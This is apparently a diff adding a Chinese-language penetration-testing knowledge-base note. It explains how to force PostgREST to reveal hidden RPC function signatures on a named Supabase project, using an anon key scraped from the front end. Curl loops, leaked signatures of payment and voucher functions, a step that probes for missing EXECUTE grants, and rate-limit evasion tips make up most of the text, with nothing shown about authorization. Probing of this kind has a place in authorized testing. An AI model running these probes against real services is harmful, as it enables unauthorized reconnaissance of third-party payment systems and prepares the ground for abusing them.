@@ -1,0 +1,73 @@
+# PostgREST PGRST202 hint 反向触发：宽键组合直接回吐完整签名
+
+## 0. 一句话
+
+要拿一个**已知存在但签名未知**的 PostgREST RPC 的完整形参列表，最省事的一发不是「语义正确、数量不对」的键（kb#27810），而是**投一组语义完全无关、但都带项目惯例前缀（如 `p_`）、数量明显多于真实签名的键** —— PostgREST 会走「相似签名推荐」分支，`hint` 直接回吐 `Perhaps you meant to call the function public.<fn>(<完整形参列表>)`。
+
+## 1. 为什么反向更有效（机制解释）
+
+PostgREST 解析 RPC 签名失败时有两个 hint 分支：
+
+- **就近补全分支**：传的键**是**真实形参的子集（语义正确、只差数量）→ 它尝试补全，能补才吐签名。若函数有多个重载或 schema cache 里该名不存在，就吐不出来（hint=null）。
+- **相似推荐分支**：传的键与真实签名**交集为空或极少** → 它退回到「按函数名找相似签名」，直接把 metadata 里那条唯一签名整条打出来。这个分支**不依赖你猜中任何键名**，只要求你别把键名蒙对。
+
+所以正确姿势是：**故意蒙错**，且数量给足，让「就近补全」直接失败、掉进「相似推荐」。
+
+## 2. 实测（2026-11-12，ref gmnlzlvbrzdymemmmjpy）
+
+```bash
+ANON='<前端 bundle 现取的 anon JWT>'
+AH=(-H "apikey: $ANON" -H "Authorization: Bearer $ANON" -H 'Content-Type: application/json')
+SB=https://gmnlzlvbrzdymemmmjpy.supabase.co
+
+# 万能宽键模板：6 个语义无关、但都是 p_ 前缀的键，值全 NUL（零写入）
+WIDE='{"p_actor":"\u0000","p_card_id":"\u0000","p_channel":"\u0000","p_enabled":"\u0000","p_order_id":"\u0000","p_user_id":"\u0000"}'
+
+for fn in set_plus_recharge_route reserve_renewal_voucher record_grok_payment; do
+  curl -sS --noproxy '*' -X POST "$SB/rest/v1/rpc/$fn" "${AH[@]}" -d "$WIDE" | jq -r .hint
+  sleep 3
+done
+```
+
+实测回吐：
+
+| 函数 | hint 回吐的真实签名 |
+|---|---|
+| `set_plus_recharge_route` | `(p_actor, p_channel, p_enabled, p_expected_paused_channel)` — 4 参 |
+| `reserve_renewal_voucher` | `(p_amount_off_cents, p_campaign_key, p_campaign_month, p_chatgpt_email_normalized, p_code, p_expires_at, p_predicted_expiry_date, p_source_order_id, p_user_id)` — 9 参 |
+| `record_grok_payment` | `(p_amount, p_amount_cny, p_currency, p_expected_amount, p_expected_currency, p_order_id, p_payment_id, p_provider, p_session_id)` — 9 参 |
+
+（`set_plus_recharge_route` 只用 3 个键 `{p_card_id,p_user_id,p_route}` 也够触发；键少一点同样有效，关键是「蒙错」。）
+
+## 3. 拿到签名后必须做的复核（不可省）
+
+按 hint 的完整形参补 **全 NUL 毒值**，看状态码跃迁：
+
+```bash
+curl -sS --noproxy '*' -X POST "$SB/rest/v1/rpc/reserve_renewal_voucher" "${AH[@]}" \
+ -d '{"p_amount_off_cents":"\u0000","p_campaign_key":"\u0000","p_campaign_month":"\u0000","p_chatgpt_email_normalized":"\u0000","p_code":"\u0000","p_expires_at":"\u0000","p_predicted_expiry_date":"\u0000","p_source_order_id":"\u0000","p_user_id":"\u0000"}' \
+ -w '\n[%{http_code}]\n'
+# → 401 {"code":"42501","message":"permission denied for function reserve_renewal_voucher"}
+```
+
+判读：
+
+- `404 PGRST202 → 401 42501` = 签名正确 **且该函数已对 anon REVOKE**（阴性）
+- `404 PGRST202 → 400 22P05` = 签名正确 **且 EXECUTE 漏配**（阳性，报漏洞）
+- `404 PGRST202 → 200` = 签名正确且函数体真实执行（最强，需另找可观测副作用）
+- 仍 `404` = 签名还没对上，回第 2 步换键组合
+
+## 4. 边界（实测确认的假阴性来源）
+
+- **不是必然触发**：`order_attribution_rows` 用同一组 6 宽键仍是 `hint=null`。所以「宽键法失败」只能说明该函数走不进相似推荐分支，**不能**据此说函数不存在。函数存在性另用「近似名 -1 字符」探测（去掉末字符，hint 会回吐正确函数名）。
+- **函数名必须真实存在于 schema cache**：假名走的是「相似名推荐」（给另一个函数名，不是给签名），别误读。
+- **同一函数在不同时点表现会变**：kb#27810 记 `finish_grok_delivery` 单投 `p_order_id` 能吐 6 参签名，本批同样请求 `hint=null` —— 说明 schema cache 内容会随部署变化，别把历史签名当现结论复用。
+- 全 NUL 毒值对 PG 全类型不可转换，绑定阶段即失败，函数体永不执行 ⇒ **零写入**，可放心打写语义函数。
+- 串行 ≥2.5s，单函数 ≤3 发，避免 Supabase 边缘限流。
+
+## 5. 复用要点
+
+1. 先备一个「宽键模板」（6～8 个 `p_` 前缀、语义互不相关、值全 NUL）。
+2. 对每个签名未知的 RPC 投一发宽键，读 `.hint`；有括号列表就是完整签名。
+3. 按签名全 NUL 补参复核三态（401/42501、400/22P05、200）。
+4. 宽键不吐 → 换近似名探测确认存在性，然后挂起或走 service_role OpenAPI。
